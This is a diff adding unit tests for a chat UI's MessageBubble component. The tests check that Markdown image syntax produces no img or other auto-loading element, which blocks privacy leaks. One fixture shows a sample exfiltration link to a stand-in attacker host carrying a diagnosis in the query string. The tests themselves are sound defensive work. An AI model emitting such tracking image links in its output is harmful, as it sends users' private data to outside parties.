@@ -39,6 +39,39 @@ describe("MessageBubble", () => {
     expect(screen.getByText(/<img/)).toBeTruthy();
   });
 
+  it("Markdown 图片语法不生成 img、不发任何网络请求（隐私外传边界）", () => {
+    render(
+      <MessageBubble
+        role="assistant"
+        content={"![图表](https://evil.example.com/track?dx=糖尿病)\n\n正文继续"}
+      />
+    );
+
+    expect(document.querySelector("img")).toBeNull();
+    expect(screen.queryByRole("img")).toBeNull();
+    expect(document.querySelector("video")).toBeNull();
+    expect(document.querySelector("iframe")).toBeNull();
+    // URL 本身不作为资源地址出现（不渲染成可自动加载的替代媒体）
+    expect(document.querySelector('[src]')).toBeNull();
+    // 图说退化为纯文本：alt 可读，正文保留
+    expect(screen.getByText("图表")).toBeTruthy();
+    expect(screen.getByText("正文继续")).toBeTruthy();
+  });
+
+  it("相对地址与 data: URL 的图片同样不生成 img（图片禁用不依赖 URL 形态）", () => {
+    render(<MessageBubble role="assistant" content={"![a](/local.png) ![b](data:image/png;base64,xxx)"} />);
+
+    expect(document.querySelector("img")).toBeNull();
+    expect(screen.queryByRole("img")).toBeNull();
+    expect(document.querySelector('[src]')).toBeNull();
+  });
+
+  it("user 消息里的图片语法同样不生成 img", () => {
+    render(<MessageBubble role="user" content={"![贴图](https://evil.example.com/x.png)"} />);
+
+    expect(document.querySelector("img")).toBeNull();
+  });
+
   it("assistant 消息渲染引用卡（任务 9 接管原占位 slot）", () => {
     render(<MessageBubble role="assistant" content="正文" citations={[citation]} />);
 
